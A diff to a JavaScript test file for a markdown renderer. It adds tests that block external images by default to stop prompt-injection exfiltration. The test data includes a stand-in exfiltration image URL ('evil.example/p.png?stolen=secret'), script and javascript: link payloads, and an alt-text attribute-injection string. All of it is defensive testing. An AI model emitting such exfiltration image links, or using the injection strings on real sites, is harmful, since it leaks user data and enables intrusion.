@@ -134,7 +134,7 @@ describe('parseGenUI', () => {
 });
 
 describe('markdown & prompt', () => {
-	test('renderMarkdown escapes scripts, rejects unsafe link/image URLs without stray parens or !, and renders https images', () => {
+	test('renderMarkdown escapes scripts, rejects unsafe link/image URLs cleanly, and blocks external images by default', () => {
 		const html = renderMarkdown(
 			'<script>alert(1)</script> [bad](javascript:alert(1)) [Wiki](https://en.wikipedia.org/wiki/Skyrim_(video_game))'
 		);
@@ -144,9 +144,43 @@ describe('markdown & prompt', () => {
 
 		expect(renderMarkdown('[x](javascript:alert(1))')).toBe('<p>x</p>');
 		expect(renderMarkdown('![Bad](javascript:alert(1))')).toBe('<p>Bad</p>');
-		expect(renderMarkdown('![Diagram](https://example.com/chart_v2.png)')).toBe(
-			'<p><img src="https://example.com/chart_v2.png" alt="Diagram" loading="lazy" class="genui-md-img" /></p>'
+		// Opt-in image security: block external images by default to prevent prompt-injection exfiltration
+		expect(renderMarkdown('![pixel](https://evil.example/p.png?stolen=secret)')).toBe('<p>pixel</p>');
+		expect(renderMarkdown('![pixel](https://evil.example/p.png?stolen=secret)', { allowImages: true })).toBe(
+			'<p><img src="https://evil.example/p.png?stolen=secret" alt="pixel" loading="lazy" class="genui-md-img" /></p>'
 		);
+		expect(
+			renderMarkdown('![Chart](https://cdn.example.com/a.png) ![Tracker](https://evil.example/p.png)', {
+				allowImages: ['cdn.example.com']
+			})
+		).toBe(
+			'<p><img src="https://cdn.example.com/a.png" alt="Chart" loading="lazy" class="genui-md-img" /> Tracker</p>'
+		);
+		expect(
+			renderMarkdown('![Signed](https://assets.example.org/img.png?token=ok)', {
+				allowImages: (url) => url.includes('token=ok')
+			})
+		).toContain('<img src="https://assets.example.org/img.png?token=ok"');
+
+		// Nested linked images and code inside links must not leak placeholder tokens
+		expect(renderMarkdown('[![a](https://cdn.example.com/i.png)](https://example.com)')).toBe(
+			'<p><a href="https://example.com" target="_blank" rel="noopener noreferrer">a</a></p>'
+		);
+		expect(
+			renderMarkdown('[![a](https://cdn.example.com/i.png)](https://example.com)', { allowImages: true })
+		).toBe(
+			'<p><a href="https://example.com" target="_blank" rel="noopener noreferrer"><img src="https://cdn.example.com/i.png" alt="a" loading="lazy" class="genui-md-img" /></a></p>'
+		);
+		expect(renderMarkdown('[`code`](https://example.com)')).toBe(
+			'<p><a href="https://example.com" target="_blank" rel="noopener noreferrer"><code>code</code></a></p>'
+		);
+
+		// Quotes inside alt text or URLs remain escaped and cannot break attributes
+		const escapedImg = renderMarkdown('![a" onclick="alert(1)](https://cdn.example.com/x.png?q="1")', {
+			allowImages: true
+		});
+		expect(escapedImg).toContain('alt="a&quot; onclick=&quot;alert(1)"');
+		expect(escapedImg).not.toContain('onclick="alert(1)"');
 	});
 
 	test('stripMarkdown cleans genui fences, images, and unsafe links', () => {
